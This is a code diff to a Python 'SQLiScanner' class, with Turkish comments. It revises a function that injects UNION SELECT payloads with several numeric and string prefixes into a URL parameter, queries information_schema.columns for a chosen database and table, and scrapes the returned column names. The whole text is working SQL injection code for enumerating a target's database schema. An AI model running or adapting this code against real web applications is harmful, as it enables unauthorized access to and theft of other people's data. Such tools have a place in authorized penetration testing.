@@ -437,20 +437,29 @@ class SQLiScanner:
             db_encoded = database.replace("'", "\\'") 
             table_encoded = table.replace("'", "\\'") 
             
-            payload = f"1' UNION SELECT {payload_str} FROM information_schema.columns WHERE table_schema='{db_encoded}' AND table_name='{table_encoded}'--"
-            test_url = self._inject_payload(url, param_name, payload)
-            response = self.session.get(test_url, timeout=self.timeout)
-            
-            col_pattern = r'\b([a-zA-Z0-9_]{2,64})\b'
-            matches = re.findall(col_pattern, response.text)
-            
-            seen = set()
-            for match in matches:
-                if match not in seen and len(match) > 1:
-                    columns.append(match)
-                    seen.add(match)
-                    if len(columns) >= 15:
-                        break
+            # Hem numeric hem string dene
+            for prefix in ["55", "55'", "1'"]:
+                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.columns WHERE table_schema='{db_encoded}' AND table_name='{table_encoded}'--"
+                test_url = self._inject_payload(url, param_name, payload)
+                response = self.session.get(test_url, timeout=self.timeout)
+                
+                if response.status_code != 200:
+                    continue
+                
+                col_pattern = r'\b([a-zA-Z0-9_]{2,64})\b'
+                matches = re.findall(col_pattern, response.text)
+                
+                seen = set()
+                for match in matches:
+                    if match not in seen and len(match) > 1:
+                        columns.append(match)
+                        seen.add(match)
+                        if len(columns) >= 15:
+                            break
+                
+                # Eger column bulunduysa dongu'den cik
+                if columns:
+                    break
             
             return columns
         except Exception as e:
